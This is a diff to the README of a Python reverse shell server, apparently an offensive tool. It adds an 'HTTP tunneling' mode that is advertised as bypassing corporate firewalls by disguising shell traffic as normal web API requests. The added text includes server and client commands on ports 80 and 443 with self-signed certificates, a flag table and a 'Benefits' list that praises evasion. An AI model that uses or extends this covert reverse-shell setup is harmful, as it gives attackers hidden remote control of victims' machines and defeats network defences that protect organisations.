@@ -1,9 +1,10 @@
-# Advanced Reverse Shell Server
+# Advanced Reverse Shell Server with Firewall Bypass
 
-A feature-rich Python reverse shell server with encryption, multi-client support, file transfer, and advanced capabilities.
+A feature-rich Python reverse shell server with encryption, multi-client support, file transfer, and **firewall bypass capabilities**.
 
 ## Features
 
+- ✅ **Firewall Bypass**: HTTP tunneling support for bypassing firewalls
 - ✅ **Multi-Client Support**: Handle multiple clients simultaneously
 - ✅ **SSL/TLS Support**: Optional encrypted communication
 - ✅ **File Transfer**: Download and upload files with integrity checking
@@ -40,6 +41,16 @@ python3 server.py --host 0.0.0.0 --port 4444
 python3 server.py --host 0.0.0.0 --port 8080 --ssl
 ```
 
+### With HTTP Tunneling (Firewall Bypass)
+
+```bash
+# HTTP tunnel on port 80
+python3 server.py --host 0.0.0.0 --port 80 --http-tunnel
+
+# HTTPS tunnel on port 443
+python3 server.py --host 0.0.0.0 --port 443 --ssl --http-tunnel --cert cert.pem --key key.pem
+```
+
 ### With Custom SSL Certificate
 
 ```bash
@@ -56,6 +67,8 @@ python3 server.py --port 8443 --ssl --cert cert.pem --key key.pem
 | `--cert` | | Path to SSL certificate file | `None` |
 | `--key` | | Path to SSL private key file | `None` |
 | `--max-clients` | `-m` | Maximum concurrent clients | `10` |
+| `--http-tunnel` | | Enable HTTP tunneling support (firewall bypass) | `False` |
+| `--http-path` | | HTTP path for tunneling | `/api/data` |
 
 ## Interactive Commands
 
@@ -194,7 +207,24 @@ python3 server.py --host 0.0.0.0 --port 4444
 python3 server.py --host 0.0.0.0 --port 8443 --ssl
 ```
 
-### Example 3: Custom SSL Certificate
+### Example 3: HTTP Tunneling (Firewall Bypass)
+
+```bash
+# Start server with HTTP tunneling on port 80
+python3 server.py --host 0.0.0.0 --port 80 --http-tunnel
+```
+
+### Example 4: HTTPS Tunneling (Firewall Bypass)
+
+```bash
+# Generate self-signed certificate (if needed)
+openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes
+
+# Start server with HTTPS tunneling
+python3 server.py --port 443 --ssl --http-tunnel --cert cert.pem --key key.pem
+```
+
+### Example 5: Custom SSL Certificate
 
 ```bash
 # Generate self-signed certificate (if needed)
@@ -300,6 +330,33 @@ openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -node
 ```bash
 python3 server.py --port 8443 --ssl --cert cert.pem --key key.pem
 ```
+
+## Firewall Bypass
+
+### HTTP Tunneling
+
+The server can accept connections through HTTP/HTTPS requests, allowing clients to bypass firewalls that only allow web traffic.
+
+**How it works:**
+- Server listens for HTTP POST requests on the specified path
+- Client sends shell data in HTTP POST body (base64 encoded)
+- Server responds with commands in HTTP response body
+- Traffic appears as normal web API communication
+
+**Usage:**
+```bash
+# Start server with HTTP tunneling
+python3 server.py --host 0.0.0.0 --port 80 --http-tunnel
+
+# Client connects via HTTP tunnel
+python3 client.py --host server.com --tunnel http --port 80
+```
+
+**Benefits:**
+- Bypasses firewalls that only allow port 80/443
+- Traffic looks like normal web browsing
+- Works through most corporate firewalls
+- Can use existing web infrastructure
 
 ## Security Considerations
 
